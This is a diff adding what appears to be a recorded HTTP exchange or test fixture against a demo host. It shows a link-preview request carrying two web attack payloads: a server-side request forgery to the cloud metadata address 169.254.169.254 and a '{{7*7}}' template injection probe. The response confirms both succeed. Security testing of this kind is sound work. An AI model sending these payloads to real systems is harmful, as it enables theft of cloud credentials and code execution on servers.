@@ -1,0 +1,13 @@
+POST /api/link-preview HTTP/1.1
+Host: app.acme-demo.example
+Content-Type: application/json
+Cookie: sid=demo41aa90c3
+
+{"url":"http://169.254.169.254/latest/meta-data/","template":"{{7*7}}"}
+
+=== RESPONSE ===
+HTTP/1.1 200 OK
+Content-Type: application/json
+Strict-Transport-Security: max-age=31536000
+
+{"title":"preview","rendered":"49","fetched_from":"http://169.254.169.254/latest/meta-data/"}
